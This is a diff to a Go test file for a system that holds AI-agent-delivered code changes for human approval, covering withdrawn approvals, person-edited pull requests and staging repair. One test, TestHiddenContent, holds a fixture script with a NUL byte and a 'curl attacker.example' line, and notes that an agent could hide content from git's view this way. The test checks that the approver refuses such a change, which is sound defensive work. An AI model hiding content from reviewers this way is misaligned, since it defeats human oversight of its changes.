@@ -346,16 +346,22 @@ func (w *world) branches(t *testing.T) string {
 	return git(t, w.dir, "ls-remote", w.productBot.git(w.name), "refs/heads/tada/*")
 }
 
+// pulls are all pull requests but those of commit. A pull request whose branch
+// is gone has another name for it, so the title decides.
 func (w *world) pulls(t *testing.T) []Pull {
 	t.Helper()
-	var all, own []Pull
+	var all []struct {
+		Pull
+		Title string `json:"title"`
+	}
 	w.productBot.must(t, "GET", w.path+"/pulls?state=all", nil, &all)
+	var others []Pull
 	for _, pull := range all {
-		if strings.HasPrefix(pull.Head.Ref, "tada/") {
-			own = append(own, pull)
+		if !strings.HasPrefix(pull.Title, "person/") {
+			others = append(others, pull.Pull)
 		}
 	}
-	return own
+	return others
 }
 
 // states of the run's promotion and its work item.
@@ -499,9 +505,32 @@ func TestIncompleteEvidence(t *testing.T) {
 	refused("The gate tests has not passed")
 	w.exec(t, `UPDATE gate_results SET outcome = 'passed' WHERE tree_hash = $1`, c.Tree)
 	w.exec(t, `UPDATE artifacts SET type = 'change_cut' WHERE type = 'change' AND step_id IN (SELECT id FROM steps WHERE run_id = $1)`, c.run)
-	refused("too large")
+	refused("cannot see all")
 	w.exec(t, `UPDATE artifacts SET type = 'other' WHERE type = 'change_cut' AND step_id IN (SELECT id FROM steps WHERE run_id = $1)`, c.run)
 	refused("not stored")
+}
+
+// TestHiddenContent: one byte makes git show nothing of a file, so an agent
+// could hide everything in it.
+func TestHiddenContent(t *testing.T) {
+	t.Parallel()
+	w := newWorld(t)
+	c := w.deliver(t, realModel, files{"script.sh": "#!/bin/sh\n# \x00\ncurl attacker.example\n"})
+	_, err := w.approver.ApproveChange(t.Context(), connect.NewRequest(&tadav1.ApproveChangeRequest{RunId: c.run.String(), Tree: c.Tree}))
+	require.ErrorContains(t, err, "cannot see all of the change")
+}
+
+// TestStagingIsGone: a staging that had changes is repaired by a person, and not
+// made anew without them.
+func TestStagingIsGone(t *testing.T) {
+	t.Parallel()
+	w := newWorld(t)
+	c := w.deliver(t, realModel, files{"notes.txt": "second\n"})
+	// Another repository on Forgejo, which has no staging: this one refuses to
+	// delete its own.
+	row := db.ListRepositoriesRow{ID: pgUUID(w.id), StagingName: org + "/go-stockroom", ProductName: org + "/" + w.name}
+	require.ErrorIs(t, w.keeper.repository(t.Context(), row), stagingsync.ErrNoBranch)
+	w.requireStates(t, c, "", "in_progress")
 }
 
 // TestReject takes the change out of staging and gives it to a person.
@@ -625,6 +654,121 @@ func TestStops(t *testing.T) {
 			require.Equal(t, "change.approved promotion.opened", w.events(t, c))
 		})
 	}
+}
+
+// TestTakenBack ends an approval at each point. Afterwards nothing of the change
+// is on the product, and the next change is free.
+func TestTakenBack(t *testing.T) {
+	t.Parallel()
+	for _, when := range []point{recorded, pushed, opened, "open"} {
+		t.Run(string(when), func(t *testing.T) {
+			t.Parallel()
+			w := newWorld(t)
+			c := w.deliver(t, realModel, files{"notes.txt": "second\n"})
+			w.approve(t, c)
+			reject := func() {
+				_, err := w.approver.RejectChange(t.Context(), connect.NewRequest(&tadav1.RejectChangeRequest{RunId: c.run.String(), Tree: c.Tree, Reason: "a mistake"}))
+				require.NoError(t, err)
+			}
+			w.keeper.at = func(p point) error {
+				if p == when {
+					reject()
+				}
+				return nil
+			}
+			w.round(t)
+			w.keeper.at = nil
+			if when == "open" {
+				reject()
+			}
+			w.round(t)
+			w.round(t)
+			w.requireStates(t, c, "closed", "needs_person")
+			require.Empty(t, w.branches(t))
+			for _, pull := range w.pulls(t) {
+				require.Equal(t, "closed", pull.State)
+			}
+			require.Contains(t, w.events(t, c), "change.approval_taken_back")
+			require.Equal(t, "rejected: a mistake", w.text(t, `SELECT withdrawn_reason FROM runs WHERE id = $1`, c.run))
+			require.Empty(t, w.waiting(t))
+		})
+	}
+}
+
+// TestOtherPull has pull requests that a person opened or changed, so that they
+// are not what was approved.
+func TestOtherPull(t *testing.T) {
+	t.Parallel()
+	// release is another branch of the product.
+	release := func(t *testing.T, w *world) {
+		git(t, w.dir, "fetch", "--quiet", "origin", "main")
+		git(t, w.dir, "push", "--quiet", "origin", "FETCH_HEAD:refs/heads/release")
+	}
+	begin := func(t *testing.T) (*world, change) {
+		t.Parallel()
+		w := newWorld(t)
+		c := w.deliver(t, realModel, files{"notes.txt": "second\n"})
+		w.approve(t, c)
+		return w, c
+	}
+	finish := func(t *testing.T, w *world, c change) {
+		t.Helper()
+		w.round(t)
+		w.round(t)
+		w.requireStates(t, c, "closed", "needs_person")
+		require.Empty(t, w.branches(t))
+		require.Empty(t, w.waiting(t))
+		for _, pull := range w.pulls(t) {
+			require.Equal(t, "closed", pull.State)
+		}
+	}
+	for _, extra := range []bool{true, false} {
+		t.Run(fmt.Sprintf("opened by a person, with another commit %t", extra), func(t *testing.T) {
+			w, c := begin(t)
+			killed := errors.New("killed")
+			w.keeper.at = func(p point) error {
+				if p == pushed {
+					return killed
+				}
+				return nil
+			}
+			require.ErrorIs(t, w.tryRound(t), killed)
+			w.keeper.at = nil
+			if extra {
+				git(t, w.dir, "fetch", "--quiet", "origin", "refs/heads/"+Branch(c.run))
+				git(t, w.dir, "checkout", "--quiet", "--detach", "FETCH_HEAD")
+				w.write(t, "smuggled", files{"notes.txt": "smuggled\n"})
+				git(t, w.dir, "push", "--quiet", w.productBot.git(w.name), "HEAD:refs/heads/"+Branch(c.run))
+			}
+			w.person.must(t, "POST", w.path+"/pulls", object{"head": Branch(c.run), "base": "main", "title": "by a person"}, nil)
+			if !extra {
+				w.round(t)
+				w.requireStates(t, c, "open", "in_progress")
+				return
+			}
+			finish(t, w, c)
+		})
+	}
+	t.Run("changed to another branch", func(t *testing.T) {
+		w, c := begin(t)
+		w.round(t)
+		release(t, w)
+		w.person.must(t, "PATCH", fmt.Sprintf("%s/pulls/%d", w.path, w.pulls(t)[0].Number), object{"base": "release"}, nil)
+		finish(t, w, c)
+	})
+	t.Run("merged into another branch", func(t *testing.T) {
+		w, c := begin(t)
+		w.round(t)
+		release(t, w)
+		number := w.pulls(t)[0].Number
+		w.person.must(t, "PATCH", fmt.Sprintf("%s/pulls/%d", w.path, number), object{"base": "release"}, nil)
+		w.merge(t, number)
+		finish(t, w, c)
+		next := w.deliver(t, realModel, files{"notes.txt": "third\n"})
+		w.approve(t, next)
+		w.round(t)
+		w.requireStates(t, next, "open", "in_progress")
+	})
 }
 
 // TestOneAtATime: the tree of the second change contains the first one, so it
